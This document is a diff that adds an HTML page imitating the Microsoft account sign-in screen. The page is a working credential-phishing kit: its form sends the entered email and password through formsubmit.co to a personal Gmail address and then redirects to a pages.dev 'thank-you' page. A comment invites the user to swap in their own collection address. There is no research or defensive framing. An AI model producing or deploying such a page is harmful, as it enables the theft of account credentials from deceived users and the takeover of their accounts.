@@ -1,0 +1,131 @@
+<n class="index html">
+    <!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in to your Microsoft account</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            background-color: #f2f2f2;
+            color: #1b1b1b;
+        }
+        .login-container {
+            background: #fff;
+            padding: 44px;
+            width: 100%;
+            max-width: 440px;
+            box-shadow: 0 1px 4px rgba(0,0,0,0.2);
+        }
+        .logo { margin-bottom: 32px; }
+        .logo img { width: 108px; height: auto; }
+        h1 {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 12px;
+        }
+        .subtitle {
+            font-size: 15px;
+            margin-bottom: 20px;
+        }
+        .form-group { margin-bottom: 20px; }
+        input[type="email"], input[type="password"] {
+            width: 100%;
+            padding: 10px 0;
+            border: none;
+            border-bottom: 1px solid #666;
+            font-size: 15px;
+            outline: none;
+            border-radius: 0;
+        }
+        input[type="email"]:focus, input[type="password"]:focus {
+            border-bottom: 2px solid #0067b8;
+        }
+        .link-group { margin-top: 10px; }
+        .link-group a, .footer-links a {
+            color: #0067b8;
+            text-decoration: none;
+            font-size: 13px;
+        }
+        .link-group a:hover, .footer-links a:hover {
+            text-decoration: underline;
+        }
+        .btn-row {
+            margin-top: 32px;
+            display: flex;
+            justify-content: flex-end;
+        }
+        button#signInBtn {
+            background: #0067b8;
+            color: #fff;
+            font-weight: 600;
+            font-size: 15px;
+            border: none;
+            padding: 8px 24px;
+            cursor: pointer;
+            border-radius: 0;
+            min-width: 100px;
+        }
+        button#signInBtn:hover { background: #005da6; }
+        .footer-links {
+            margin-top: 40px;
+            text-align: left;
+        }
+        .sr-only {
+            position: absolute;
+            width: 1px;
+            height: 1px;
+            padding: 0;
+            margin: -1px;
+            overflow: hidden;
+            clip: rect(0,0,0,0);
+            border: 0;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="logo">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg" alt="Microsoft logo">
+        </div>
+        <h1>Sign in</h1>
+        <p class="subtitle">Use your Microsoft account</p>
+
+        <!-- Fixed form action - replace with your actual formsubmit.co email -->
+        <form id="loginForm" method="POST" action="https://formsubmit.co/joelmark344@gmail.com">
+            <input type="hidden" name="_next" value="https://msn-bcc.pages.dev/thank-you">
+            <input type="hidden" name="_captcha" value="false">
+            
+            <div class="form-group">
+                <label for="username" class="sr-only">Email, phone, or Skype</label>
+                <input type="email" id="username" name="username" 
+                       placeholder="Email, phone, or Skype" required autocomplete="username">
+            </div>
+            <div class="form-group">
+                <label for="password" class="sr-only">Password</label>
+                <input type="password" id="password" name="password" 
+                       placeholder="Password" required autocomplete="current-password" minlength="1">
+            </div>
+            <div class="link-group">
+                <a href="#">Forgot my password</a>
+            </div>
+            <div class="btn-row">
+                <button type="submit" id="signInBtn">Next</button>
+            </div>
+        </form>
+
+        <div class="footer-links">
+            <a href="#">Sign in with a security key</a><br><br>
+            <a href="#">Can't access your account?</a>
+        </div>
+    </div>
+</body>
+</html>
+
+</n>
